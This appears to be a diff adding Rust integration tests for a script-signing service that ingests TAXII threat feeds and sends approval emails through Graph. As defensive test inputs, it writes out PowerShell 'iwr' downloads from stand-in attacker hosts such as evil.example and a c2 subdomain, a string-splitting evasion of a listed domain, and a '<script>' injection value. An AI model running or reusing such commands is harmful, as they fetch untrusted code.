@@ -1,0 +1,453 @@
+//! Email through Graph and threat lists over TAXII, against stand-ins for both.
+use super::*;
+use brigalow_core::intel::{Kind, OnMatch};
+use brigalow_server::{intake::Service, mail, portal::Portal, threats};
+use std::{io::BufRead, os::unix::fs::PermissionsExt, path::PathBuf};
+
+pub(crate) struct Outside {
+    dir: tempfile::TempDir,
+    _child: ChildGuard,
+    https: String,
+    identity: String,
+}
+impl Outside {
+    pub(crate) fn start() -> Self {
+        let dir = tempfile::tempdir().unwrap();
+        for (name, content) in [("status", "202"), ("feed", "200"), ("objects.json", "[]")] {
+            std::fs::write(dir.path().join(name), content).unwrap();
+        }
+        let secret = dir.path().join("secret");
+        std::fs::write(&secret, "feed-password").unwrap();
+        std::fs::set_permissions(&secret, std::fs::Permissions::from_mode(0o600)).unwrap();
+        let mut child = ChildGuard(
+            std::process::Command::new("python3")
+                .arg(concat!(
+                    env!("CARGO_MANIFEST_DIR"),
+                    "/../../deploy/dev/test_graph_taxii.py"
+                ))
+                .arg(std::env::var("BRIGALOW_TEST_TLS_CERT_FILE").unwrap())
+                .arg(std::env::var("BRIGALOW_TEST_TLS_KEY_FILE").unwrap())
+                .arg(dir.path())
+                .stdout(std::process::Stdio::piped())
+                .spawn()
+                .unwrap(),
+        );
+        let mut ports = String::new();
+        std::io::BufReader::new(child.0.stdout.take().unwrap())
+            .read_line(&mut ports)
+            .unwrap();
+        let (https, identity) = ports.trim().split_once(' ').unwrap();
+        Self {
+            https: format!("https://127.0.0.1:{https}"),
+            identity: format!("http://127.0.0.1:{identity}/msi/token"),
+            dir,
+            _child: child,
+        }
+    }
+    pub(crate) fn say(&self, file: &str, text: &str) {
+        std::fs::write(self.dir.path().join(file), text).unwrap();
+    }
+    fn ca() -> Option<PathBuf> {
+        Some(std::env::var("BRIGALOW_TEST_DB_CA_FILE").unwrap().into())
+    }
+    pub(crate) fn feed(&self, org: Uuid) -> threats::Config {
+        threats::Config {
+            org,
+            name: "Example CERT".into(),
+            url: format!("{}/api/collections/1/", self.https),
+            username: Some("agency".into()),
+            secret_file: Some(self.dir.path().join("secret")),
+            secret_env: None,
+            tls_ca_file: Self::ca(),
+            every_minutes: 60,
+            on_match: OnMatch::Block,
+            min_confidence: 0,
+            ignore: vec![],
+        }
+    }
+    fn mailer(&self, org: Uuid) -> Arc<mail::Mailer> {
+        let config = mail::Config {
+            org,
+            from: "brigalow@example.test".into(),
+            client_id: Uuid::from_u128(7),
+            graph_url: self.https.clone(),
+            tls_ca_file: Self::ca(),
+            remind_after_hours: vec![24],
+            remind_before_hours: vec![24],
+            time_zone: "Australia/Brisbane".into(),
+        };
+        let identity = brigalow_crypto::azure::ManagedIdentity::new(
+            &self.identity,
+            "test-header".into(),
+            config.client_id,
+            &self.https,
+        )
+        .unwrap();
+        Arc::new(mail::Mailer::new(&config, "https://brigalow.test/", identity).unwrap())
+    }
+    /// Who was written to, the subject and the page, oldest first.
+    fn sent(&self) -> Vec<(String, String, String)> {
+        std::fs::read_to_string(self.dir.path().join("mail.jsonl"))
+            .unwrap_or_default()
+            .lines()
+            .map(|line| {
+                let value: Value = serde_json::from_str(line).unwrap();
+                assert_eq!(value["saveToSentItems"], false);
+                let m = &value["message"];
+                assert_eq!(m["toRecipients"].as_array().unwrap().len(), 1);
+                let text = |v: &Value| v.as_str().unwrap().to_string();
+                (
+                    text(&m["toRecipients"][0]["emailAddress"]["address"]),
+                    text(&m["subject"]),
+                    text(&m["body"]["content"]),
+                )
+            })
+            .collect()
+    }
+}
+fn indicator(n: u32, pattern: &str) -> Value {
+    json!({"type":"indicator","spec_version":"2.1","id":format!("indicator--{n}"),"pattern_type":"stix",
+           "pattern":pattern,"name":format!("Loader <b>{n}</b>"),"valid_from":"2026-01-01T00:00:00Z"})
+}
+fn listing(objects: &[(u32, Value)]) -> String {
+    let all: Vec<_> = objects
+        .iter()
+        .map(|(second, o)| json!([format!("2026-12-01T00:00:{second:02}.000000Z"), o]))
+        .collect();
+    serde_json::to_string(&all).unwrap()
+}
+#[tokio::test(flavor = "multi_thread", worker_threads = 2)]
+async fn at_intel_01_a_feed_is_followed_and_never_trusted() {
+    let f = fixture().await;
+    let tenant = f.store.tenant(f.orgs[0]);
+    let outside = Outside::start();
+    let config = outside.feed(f.orgs[0]);
+    let feeds = tokio::task::spawn_blocking(move || threats::build(&[config]).unwrap())
+        .await
+        .unwrap();
+    let feed = &feeds[0];
+    let objects = vec![
+        (1, indicator(1, "[domain-name:value = 'evil.example']")),
+        (2, indicator(2, "[ipv4-addr:value = '203.0.113.0/24']")),
+        (
+            3,
+            indicator(
+                3,
+                "[file:name = 'x' AND domain-name:value = 'maybe.example']",
+            ),
+        ),
+        (4, json!({"type":"malware","id":"malware--1"})),
+        (
+            5,
+            indicator(4, "[url:value = 'https://ok.example/bad.ps1']"),
+        ),
+    ];
+    outside.say("objects.json", &listing(&objects));
+
+    // Every way a feed can go wrong leaves things as they were, and says why.
+    for (answer, why) in [
+        ("503", "too busy"),
+        ("401", "username or password"),
+        ("302", "redirected"),
+        ("406", "TAXII 2.1"),
+        ("500", "error"),
+    ] {
+        outside.say("feed", answer);
+        assert!(!feed.refresh(&tenant).await.unwrap());
+        let state = tenant.threat_feed(&feed.name).await.unwrap();
+        assert!(state.problem.unwrap().contains(why), "{answer}");
+        assert!(state.failing_since.is_some() && state.indicators == 0);
+    }
+    // Then all the pages arrive, and it carries on from there.
+    outside.say("feed", "200");
+    assert!(feed.refresh(&tenant).await.unwrap());
+    let state = tenant.threat_feed(&feed.name).await.unwrap();
+    assert_eq!((state.indicators, state.unused), (3, 1));
+    assert!(state.failing_since.is_none());
+    assert_eq!(
+        state.added_after.as_deref(),
+        Some("2026-12-01T00:00:05.000000Z")
+    );
+    assert!(!feed.refresh(&tenant).await.unwrap());
+
+    let names = vec![feed.name.clone()];
+    let look = |text: &str| {
+        let (all, _) = brigalow_core::intel::observables(text);
+        let (tenant, names) = (tenant.clone(), names.clone());
+        async move { tenant.listed(&names, &all).await.unwrap() }
+    };
+    let found =
+        look("iwr https://evil.example/a\nping 203.0.113.77\niwr https://c2.evil.example").await;
+    let told: Vec<_> = found
+        .iter()
+        .map(|m| (m.kind, m.found.as_str(), m.line))
+        .collect();
+    assert!(told.contains(&(Kind::Domain, "evil.example", Some(1))));
+    assert!(told.contains(&(Kind::Range, "203.0.113.77", Some(2))));
+    assert_eq!(look("# maybe.example and ok.example").await, []);
+    // Another organisation sees none of it, and neither does a feed that's been switched off.
+    let (all, _) = brigalow_core::intel::observables("evil.example");
+    let other = f.store.tenant(f.orgs[1]);
+    assert_eq!(other.listed(&names, &all).await.unwrap(), []);
+    assert_eq!(tenant.listed(&[], &all).await.unwrap(), []);
+
+    // A withdrawn or changed indicator stops matching.
+    let mut gone = indicator(1, "[domain-name:value = 'evil.example']");
+    gone["revoked"] = json!(true);
+    let changed = indicator(4, "[domain-name:value = 'new.example']");
+    outside.say("objects.json", &listing(&[(6, gone), (7, changed)]));
+    assert!(feed.refresh(&tenant).await.unwrap());
+    assert_eq!(look("iwr https://evil.example/a").await, []);
+    assert_eq!(look("iwr https://ok.example/bad.ps1").await, []);
+    assert_eq!(look("iwr https://new.example/").await.len(), 1);
+    f.store.close().await;
+    f.admin.close().await;
+}
+/// Part of the portal test, which has a key, policies and a scripted sandbox ready.
+pub(crate) async fn a_feed_changes_what_can_be_signed(
+    f: &mut Fixture,
+    service: Service,
+    author: &(String, String),
+    reviewer: &(String, String),
+    admin: &(String, String),
+) {
+    use super::intake::{fetch, id_from, settle, upload};
+    let org = f.orgs[0];
+    let tenant = f.store.tenant(org);
+    let outside = Outside::start();
+    let config = outside.feed(org);
+    let feeds = tokio::task::spawn_blocking(move || threats::build(&[config]).unwrap())
+        .await
+        .unwrap();
+    let old = f.router.clone();
+    let site = |feeds: &[Arc<threats::Feed>]| {
+        application(AppState {
+            intake: Some(service.clone()),
+            portal: Portal {
+                threats: feeds.to_vec(),
+                ..Default::default()
+            },
+            workers: Default::default(),
+            rate_limit: Default::default(),
+            gates: Default::default(),
+            notifications: Default::default(),
+            tsa: None,
+            keys: Some(f.keys.clone()),
+            store: f.store.clone(),
+            mode: Mode::Lab,
+            identity: Some(f.identity.clone()),
+        })
+    };
+    f.router = site(&feeds);
+    let send = |name: &'static str, text: &'static str| {
+        let f = &*f;
+        async move {
+            let id = id_from(&upload(f, author, &[(name, text.as_bytes())]).await.1);
+            let status = settle(f, author, id).await["status"]
+                .as_str()
+                .unwrap()
+                .to_string();
+            let page = fetch(f, author, &format!("/orgs/{org}/scripts/{id}"))
+                .await
+                .2;
+            (id, status, String::from_utf8(page).unwrap())
+        }
+    };
+    // Before a list has loaded, a script is signed and its page says the list wasn't used.
+    let (signed, status, page) = send("Early.ps1", "iwr https://later.example/a").await;
+    assert_eq!(status, "signed");
+    assert!(page.contains("threat list hasn\u{2019}t loaded yet"));
+
+    outside.say(
+        "objects.json",
+        &listing(&[
+            (1, indicator(1, "[domain-name:value = 'evil.example']")),
+            (2, indicator(2, "[file:hashes.'SHA-256' = 'c0535e4be2b79ffd93291305436bf889314e4a3faec05ecffcbb7df31ad9e51a']")),
+        ]),
+    );
+    threats::tick(&tenant, &feeds).await.unwrap();
+    let (_, status, page) = send("Listed.ps1", "$u = 'ev' + 'il.example'").await;
+    assert_eq!(status, "blocked");
+    assert!(page.contains("Mentions evil.example, which is on the Example CERT threat list"));
+    assert!(!page.contains("<b>1</b>") && page.contains("Line 1"));
+    // One under a listed domain might be someone else's, so a person decides.
+    let (_, status, _) = send("Under.ps1", "iwr https://www.evil.example").await;
+    assert_eq!(status, "awaiting_approval");
+    // The file itself, whatever it says. That's the SHA-256 of "Hello world!".
+    let (_, status, page) = send("Known.ps1", "Hello world!").await;
+    assert_eq!(status, "blocked");
+    assert!(page.contains("This file is on the Example CERT threat list"));
+
+    // A signed script that's listed later can't be downloaded any more, and administrators see it.
+    let download = format!("/orgs/{org}/scripts/{signed}/download");
+    assert_eq!(fetch(f, author, &download).await.0, 200);
+    outside.say(
+        "objects.json",
+        &listing(&[(3, indicator(3, "[domain-name:value = 'later.example']"))]),
+    );
+    assert!(feeds[0].refresh(&tenant).await.unwrap());
+    threats::tick(&tenant, &feeds).await.unwrap();
+    assert_eq!(fetch(f, author, &download).await.0, 409);
+    let api = format!("/v1/orgs/{org}/scripts/{signed}/signed");
+    assert_eq!(fetch(f, author, &api).await.0, 409);
+    let page = fetch(f, author, &format!("/orgs/{org}/scripts/{signed}"))
+        .await
+        .2;
+    let page = String::from_utf8(page).unwrap();
+    assert!(page.contains("This signed script is now on a threat list"));
+    assert!(!page.contains("Download signed script"));
+    let lists = fetch(f, admin, &format!("/orgs/{org}/threats")).await;
+    let lists_page = String::from_utf8(lists.2).unwrap();
+    assert!(
+        lists.0 == 200 && lists_page.contains("Early.ps1") && lists_page.contains("later.example")
+    );
+    assert_eq!(
+        fetch(f, reviewer, &format!("/orgs/{org}/threats")).await.0,
+        403
+    );
+
+    // Told to ignore that name, Brigalow lets it out again.
+    let mut config = outside.feed(org);
+    config.ignore = vec!["later.example".into()];
+    let calmer = tokio::task::spawn_blocking(move || threats::build(&[config]).unwrap())
+        .await
+        .unwrap();
+    f.router = site(&calmer);
+    assert_eq!(fetch(f, author, &download).await.0, 200);
+    f.router = old;
+}
+#[tokio::test(flavor = "multi_thread", worker_threads = 2)]
+async fn at_mail_01_people_hear_once_about_what_needs_them() {
+    let f = fixture().await;
+    let org = f.orgs[0];
+    let tenant = f.store.tenant(org);
+    let outside = Outside::start();
+    let mailer = {
+        let outside = &outside;
+        tokio::task::block_in_place(|| outside.mailer(org))
+    };
+    let state = AppState {
+        intake: None,
+        portal: Portal {
+            mail: vec![mailer.clone()],
+            ..Default::default()
+        },
+        workers: Default::default(),
+        rate_limit: Default::default(),
+        gates: Default::default(),
+        notifications: Default::default(),
+        tsa: None,
+        keys: Some(f.keys.clone()),
+        store: f.store.clone(),
+        mode: Mode::Lab,
+        identity: Some(f.identity.clone()),
+    };
+    for (who, name, login, roles) in [
+        ("priya", "Priya", "priya@example.test", vec![Role::OrgAdmin]),
+        (
+            "alex",
+            "Alex <script>",
+            "alex@example.test",
+            vec![Role::Approver],
+        ),
+        ("jo", "Jo", "jo", vec![Role::Approver]),
+        (
+            "sam",
+            "Sam",
+            "sam@example.test",
+            vec![Role::Submitter, Role::Approver],
+        ),
+        ("lee", "Lee", "lee@example.test", vec![Role::Approver]),
+        ("kim", "Kim", "kim@example.test", vec![]),
+    ] {
+        tenant
+            .remember_person(who, name, Some(login), &roles)
+            .await
+            .unwrap();
+    }
+    let blocked = brigalow_store::access::Access {
+        blocked: true,
+        ..Default::default()
+    };
+    tenant.set_access("priya", "lee", &blocked).await.unwrap();
+    let request = |id: Uuid, name: &str, left: i64| {
+        json!({"submission":{"request_id":id,"policy":f.objects[0][2],"digest_alg":"sha256","digest":vec![1;32],
+                   "artifact_name":name,"format":"raw","metadata":{}},
+               "project":f.objects[0][0],"requester":"sam","verified_claims":{},"state":"awaiting_approval","policy":null,"key":null,
+               "output":null,"timestamp":null,"failure":null,
+               "approval":{"rule":{"approvers":["role:approver"],"required":1,"ttl_seconds":604_800},
+                           "requester":"sam","expires_at":auth::now() + left,"decisions":{}}})
+    };
+    let put = |id: Uuid, name: &'static str, left: i64| {
+        let (record, admin) = (request(id, name, left), f.admin.clone());
+        let (project, policy) = (f.objects[0][0], f.objects[0][2]);
+        async move {
+            serde_json::from_value::<brigalow_core::policy::SignRequest>(record.clone()).unwrap();
+            sqlx::query("INSERT INTO brigalow.sign_requests (org_id,id,project_id,policy_id,state,record) VALUES ($1,$2,$3,$4,'awaiting_approval',$5)")
+                .bind(org).bind(id).bind(project).bind(policy).bind(record).execute(&admin).await.unwrap();
+        }
+    };
+    let (first, second) = (Uuid::new_v4(), Uuid::new_v4());
+    let week = 604_800;
+    put(first, "One.ps1", week - 60).await;
+    put(second, "Two.ps1", week - 60).await;
+
+    // While Graph refuses, nothing is lost, the page says why, and only one person is tried.
+    outside.say("status", "403");
+    mailer.plan(&state, &tenant).await.unwrap();
+    mailer.deliver(&state, &tenant, 0).await.unwrap();
+    assert!(outside.sent().is_empty());
+    let status = tenant.mail_status().await.unwrap();
+    assert!(status
+        .problem
+        .unwrap()
+        .contains("isn\u{2019}t allowed to send"));
+    assert!(status.waiting > 0);
+
+    // Then each person gets one message with everything in it, however often we look.
+    outside.say("status", "202");
+    sqlx::query("UPDATE brigalow.outbox SET next_try=clock_timestamp()")
+        .execute(&f.admin)
+        .await
+        .unwrap();
+    for _ in 0..3 {
+        mailer.plan(&state, &tenant).await.unwrap();
+        mailer.deliver(&state, &tenant, 0).await.unwrap();
+    }
+    let sent = outside.sent();
+    let to = |who: &str| sent.iter().filter(|(t, ..)| t == who).collect::<Vec<_>>();
+    // Not the author, though they're an approver. Not the blocked one, nor the one with no address.
+    assert_eq!(sent.len(), 2, "{sent:?}");
+    let alex = to("alex@example.test")[0];
+    assert_eq!(alex.1, "2 scripts need your review");
+    assert!(alex.2.contains("One.ps1") && alex.2.contains("Two.ps1") && alex.2.contains("Sam"));
+    assert!(alex.2.contains(&format!(
+        "https://brigalow.test/orgs/{org}/requests/{first}"
+    )));
+    assert!(!alex.2.contains("<script>") && !alex.2.to_lowercase().contains("approve this"));
+    // Brisbane has no daylight saving, so this holds all year.
+    assert!(alex.2.contains(" AEST") && !alex.2.contains("UTC"));
+    let priya = to("priya@example.test")[0];
+    assert_eq!(priya.1, "Kim is waiting for access to Brigalow");
+    assert!(tenant.mail_status().await.unwrap().problem.is_none());
+
+    // A day later there's one reminder. Something already decided isn't mentioned.
+    for (id, left) in [(first, week - 90_000), (second, week - 90_000)] {
+        sqlx::query("UPDATE brigalow.sign_requests SET record=jsonb_set(record,'{approval,expires_at}',to_jsonb($2::bigint)) WHERE id=$1")
+            .bind(id).bind(auth::now() + left).execute(&f.admin).await.unwrap();
+    }
+    mailer.plan(&state, &tenant).await.unwrap();
+    sqlx::query("UPDATE brigalow.sign_requests SET state='expired', closed_at=clock_timestamp(), record=jsonb_set(record,'{state}','\"expired\"') WHERE id=$1")
+        .bind(second).execute(&f.admin).await.unwrap();
+    mailer.plan(&state, &tenant).await.unwrap();
+    mailer.deliver(&state, &tenant, 0).await.unwrap();
+    let later = outside.sent()[2..].to_vec();
+    assert_eq!(later.len(), 2, "{later:?}");
+    let reminder = later.iter().find(|m| m.0 == "alex@example.test").unwrap();
+    assert_eq!(reminder.1, "One.ps1 needs your review");
+    assert!(!reminder.2.contains("Two.ps1"));
+    let outcome = later.iter().find(|m| m.0 == "sam@example.test").unwrap();
+    assert_eq!(outcome.1, "Two.ps1: not reviewed in time");
+    f.store.close().await;
+    f.admin.close().await;
+}
